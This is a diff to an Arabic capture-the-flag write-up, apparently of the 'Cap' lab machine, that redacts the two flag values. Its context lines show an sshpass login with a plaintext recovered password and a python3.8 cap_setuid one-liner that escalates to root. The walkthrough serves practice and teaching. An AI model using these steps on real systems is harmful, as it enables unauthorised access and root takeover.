@@ -64,7 +64,7 @@ strings cap0.pcap | grep -iE &#x27;USER|PASS&#x27;</pre>
 <p>البيانات تعمل عبر SSH (وتعمل أيضاً عبر FTP — نفس الحساب المحلي). user.txt في المجلد الرئيسي دون أي التفاف.</p>
 <pre class="cmd" data-cmd="sshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.156.253 &#x27;cat ~/user.txt&#x27;">sshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.156.253 &#x27;cat ~/user.txt&#x27;</pre>
 <figure><img src="/assets/shots/cap/04-user.png" alt="الإثبات الأول." loading="lazy"><figcaption>الإثبات الأول.</figcaption></figure>
-<div class="flagbox"><div class="lab">FLAG</div><div class="val">ee255326af06a65ed4cc7b2088aa983a</div></div>
+<div class="flagbox"><div class="lab">FLAG</div><div class="val">REDACTED</div></div>
 </section><section id="privesc" class="reveal">
 <h2><span class="idx">05</span>الآلة اسمها Cap لسبب</h2>
 <p>getcap -r / يجيب فوراً: /usr/bin/python3.8 يحمل cap_setuid. مفسّر بصلاحية setuid هو غلاف root بخطوات إضافية — سطر واحد، بلا مترجم، بلا بهلوانيات GTFOBins خارج os.setuid(0) المعتاد.</p>
@@ -72,7 +72,7 @@ strings cap0.pcap | grep -iE &#x27;USER|PASS&#x27;</pre>
 /usr/bin/python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;cat /root/root.txt&quot;)&#x27;">getcap -r / 2&gt;/dev/null
 /usr/bin/python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;cat /root/root.txt&quot;)&#x27;</pre>
 <div class="figflow"><figure><img src="/assets/shots/cap/05-getcap.png" alt="يميناً: قائمة الصلاحيات. يساراً: السطر الواحد والإثبات الثاني." loading="lazy"><figcaption>يميناً: قائمة الصلاحيات. يساراً: السطر الواحد والإثبات الثاني.</figcaption></figure><figure><img src="/assets/shots/cap/06-root.png" alt="يميناً: قائمة الصلاحيات. يساراً: السطر الواحد والإثبات الثاني." loading="lazy"><figcaption>يميناً: قائمة الصلاحيات. يساراً: السطر الواحد والإثبات الثاني.</figcaption></figure></div>
-<div class="flagbox"><div class="lab">FLAG</div><div class="val">3a56b3519a82e75172d1010a24be5561</div></div>
+<div class="flagbox"><div class="lab">FLAG</div><div class="val">REDACTED</div></div>
 <div class="box warn"><div class="bt">اقرأ اسم الآلة</div><p>حين يكون اسم الآلة Cap والترقية عبر capability، فالتلميح كان في العنوان. sudo -l كان طريقاً مسدوداً — الآلة لم تُعدّ sudo أصلاً.</p></div>
 </section><section id="wrap" class="reveal">
 <h2><span class="idx">06</span>إغلاق الحلقة</h2>
